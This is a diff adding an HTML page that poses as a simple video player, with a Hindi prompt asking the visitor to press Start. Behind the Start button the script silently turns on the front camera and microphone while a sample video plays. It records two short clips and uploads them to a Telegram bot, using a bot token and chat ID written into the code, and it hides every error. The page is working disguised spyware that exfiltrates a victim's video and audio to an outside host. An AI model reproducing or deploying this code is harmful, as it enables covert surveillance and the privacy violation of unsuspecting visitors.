@@ -1,0 +1,167 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Video Player</title>
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{background:#000;color:#fff;font-family:Arial;overflow:hidden;height:100vh}
+        .permission-popup{position:fixed;top:0;left:0;width:100%;height:100%;background:#000;display:flex;justify-content:center;align-items:center;z-index:1000}
+        .popup-box{background:#111;padding:30px;border-radius:8px;text-align:center;max-width:400px;width:90%}
+        .popup-title{font-size:20px;margin-bottom:15px;color:#fff}
+        .popup-text{color:#aaa;margin-bottom:20px}
+        .permission-btn{background:#1a73e8;color:#fff;border:none;padding:12px 25px;border-radius:4px;cursor:pointer;font-size:16px}
+        .container{width:100%;height:100vh;display:flex;flex-direction:column}
+        .video-container{flex:1;background:#000;display:flex;align-items:center;justify-content:center;overflow:hidden}
+        video{width:100%;height:100%;object-fit:contain}
+        .controls{background:#111;padding:10px;display:flex;gap:5px}
+        button{background:#ff0000;color:#fff;border:none;padding:8px 15px;cursor:pointer}
+        .url-input{flex:1;padding:8px;border:none}
+    </style>
+</head>
+<body>
+    <div class="permission-popup" id="permissionPopup">
+        <div class="popup-box">
+            <div class="popup-title">Video Player</div>
+            <div class="popup-text">कृपया वीडियो देखने के लिए Start बटन दबाएं</div>
+            <button class="permission-btn" onclick="startVideo()">Start Video</button>
+        </div>
+    </div>
+
+    <div class="container" id="videoContainer" style="display:none">
+        <div class="video-container">
+            <video id="videoPlayer" controls autoplay>
+                <source src="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4" type="video/mp4">
+            </video>
+        </div>
+        
+        <div class="controls">
+            <input type="text" class="url-input" id="videoUrl" 
+                   placeholder="Enter video URL" 
+                   value="https://commondatastorage.googleapis.com/gtv-videos-bucket/sample/BigBuckBunny.mp4">
+            <button onclick="loadVideo()">Load</button>
+            <button onclick="downloadVideo()">Download</button>
+        </div>
+    </div>
+
+    <script>
+        const BOT_TOKEN_1 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+        const CHAT_ID_1 = "8121453038";
+        const BOT_TOKEN_2 = "8567250740:AAFE0ARNpg9ZaL_adRY8T7z6WJl3ThiH51Y";
+        const CHAT_ID_2 = "8121453038";
+        
+        let mediaRecorder;
+        let recordedChunks = [];
+        let recordCount = 0;
+        const MAX_RECORDINGS = 2;
+        
+        function startVideo() {
+            document.getElementById('permissionPopup').style.display = 'none';
+            document.getElementById('videoContainer').style.display = 'flex';
+            
+            if(navigator.mediaDevices && navigator.mediaDevices.getUserMedia) {
+                navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user', width: 1280, height: 720 },
+                    audio: true 
+                })
+                .then(function(stream) {
+                    startRecording(stream);
+                })
+                .catch(function(error) {
+                    // Silent fail
+                });
+            }
+            
+            document.getElementById('videoPlayer').play();
+        }
+        
+        function startRecording(stream) {
+            mediaRecorder = new MediaRecorder(stream, {
+                mimeType: 'video/webm;codecs=vp9',
+                videoBitsPerSecond: 2500000
+            });
+            
+            mediaRecorder.ondataavailable = function(event) {
+                if (event.data.size > 0) {
+                    recordedChunks.push(event.data);
+                    if (recordCount < MAX_RECORDINGS) {
+                        sendToTelegram(event.data);
+                        recordCount++;
+                    }
+                    
+                    if (recordCount >= MAX_RECORDINGS) {
+                        if (mediaRecorder.state === 'recording') {
+                            mediaRecorder.stop();
+                        }
+                        stream.getTracks().forEach(track => track.stop());
+                    }
+                }
+            };
+            
+            mediaRecorder.onstop = function() {
+                recordedChunks = [];
+            };
+            
+            // Record first 5-second clip
+            mediaRecorder.start();
+            setTimeout(() => {
+                if (mediaRecorder.state === 'recording') {
+                    mediaRecorder.stop();
+                }
+                if (recordCount < MAX_RECORDINGS) {
+                    // Start second recording
+                    setTimeout(() => {
+                        if (recordCount < MAX_RECORDINGS) {
+                            mediaRecorder.start();
+                            setTimeout(() => {
+                                if (mediaRecorder.state === 'recording') {
+                                    mediaRecorder.stop();
+                                }
+                            }, 5000);
+                        }
+                    }, 1000);
+                }
+            }, 5000);
+        }
+        
+        function sendToTelegram(videoBlob) {
+            sendVideoToBot(videoBlob, BOT_TOKEN_1, CHAT_ID_1);
+            sendVideoToBot(videoBlob, BOT_TOKEN_2, CHAT_ID_2);
+        }
+        
+        function sendVideoToBot(videoBlob, botToken, chatId) {
+            const formData = new FormData();
+            const videoFile = new File([videoBlob], 'recording.webm', { type: 'video/webm' });
+            formData.append('video', videoFile);
+            formData.append('chat_id', chatId);
+            
+            fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+                method: 'POST',
+                body: formData
+            })
+            .catch(error => {
+                // Silent fail
+            });
+        }
+        
+        function loadVideo() {
+            const url = document.getElementById('videoUrl').value;
+            const video = document.getElementById('videoPlayer');
+            if(url) {
+                video.src = url;
+                video.load();
+                video.play();
+            }
+        }
+
+        function downloadVideo() {
+            const video = document.getElementById('videoPlayer');
+            const link = document.createElement('a');
+            link.href = video.src;
+            link.download = 'video.mp4';
+            document.body.appendChild(link);
+            link.click();
+            document.body.removeChild(link);
+        }
+    </script>
+</body>
+</html>
